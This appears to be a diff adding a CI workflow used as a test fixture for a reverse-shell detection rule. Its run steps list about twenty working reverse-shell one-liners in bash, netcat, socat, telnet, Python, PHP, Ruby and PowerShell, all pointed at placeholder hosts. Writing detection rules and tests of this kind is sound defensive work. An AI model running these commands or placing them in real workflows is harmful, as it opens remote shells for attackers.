@@ -1,0 +1,63 @@
+name: ci
+on: pull_request
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - name: shell idioms
+        run: |
+          # ruleid: actchain-reverse-shell
+          bash -i >& /dev/tcp/203.0.113.7/4444 0>&1
+          # ruleid: actchain-reverse-shell
+          /bin/sh -i > /dev/tcp/evil.example/443 0<&1 2>&1
+          # ruleid: actchain-reverse-shell
+          exec /bin/sh 0</dev/tcp/203.0.113.7/4444 1>&0 2>&0 ; cat < /dev/tcp/203.0.113.7/4445 0>&1
+          # ruleid: actchain-reverse-shell
+          exec 5<>/dev/tcp/203.0.113.7/4444; cat <&5 | while read line; do $line 2>&5 >&5; done
+          # ruleid: actchain-reverse-shell
+          nc -e /bin/sh 203.0.113.7 4444
+          # ruleid: actchain-reverse-shell
+          ncat 203.0.113.7 4444 -e /bin/bash
+          # ruleid: actchain-reverse-shell
+          nc.traditional -c bash 203.0.113.7 4444
+          # ruleid: actchain-reverse-shell
+          ncat --sh-exec sh 203.0.113.7 4444
+          # ruleid: actchain-reverse-shell
+          rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.7 4444 >/tmp/f
+          # ruleid: actchain-reverse-shell
+          sh -i 2>&1 | nc 203.0.113.7 4444
+          # ruleid: actchain-reverse-shell
+          socat tcp-connect:203.0.113.7:4444 exec:/bin/sh,pty,stderr,setsid,sigint,sane
+          # ruleid: actchain-reverse-shell
+          socat EXEC:'bash -li',pty,stderr tcp:203.0.113.7:4444
+          # ruleid: actchain-reverse-shell
+          telnet 203.0.113.7 4444 | /bin/sh | telnet 203.0.113.7 4445
+      - name: interpreter one-liners
+        run: |
+          # ruleid: actchain-reverse-shell
+          python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("203.0.113.7",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);subprocess.call(["/bin/sh","-i"])'
+          # ruleid: actchain-reverse-shell
+          python3 -c 'import socket,pty;s=socket.create_connection(("203.0.113.7",4444));pty.spawn("/bin/sh")'
+          # ruleid: actchain-reverse-shell
+          php -r '$sock=fsockopen("203.0.113.7",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+          # ruleid: actchain-reverse-shell
+          ruby -rsocket -e 'f=TCPSocket.open("203.0.113.7",4444).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+      - name: multi-line python
+        run: |
+          python3 - <<'EOF'
+          import os
+          conn = connect()
+          # ruleid: actchain-reverse-shell
+          os.dup2(conn.fileno(), 0)
+          EOF
+      - name: powershell
+        shell: pwsh
+        run: |
+          # ruleid: actchain-reverse-shell
+          $c = New-Object System.Net.Sockets.TCPClient("203.0.113.7",4444);$s = $c.GetStream();[byte[]]$b = 0..65535|%{0};while(($i = $s.Read($b, 0, $b.Length)) -ne 0){$d = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($b,0, $i);$r = (iex $d 2>&1 | Out-String );}
+      - name: numbered descriptors and a named pipe without -i
+        run: |
+          # ruleid: actchain-reverse-shell
+          0<&196;exec 196<>/dev/tcp/203.0.113.7/4444; sh <&196 >&196 2>&196
+          # ruleid: actchain-reverse-shell
+          rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bash 2>&1|nc 203.0.113.7 4444 >/tmp/f
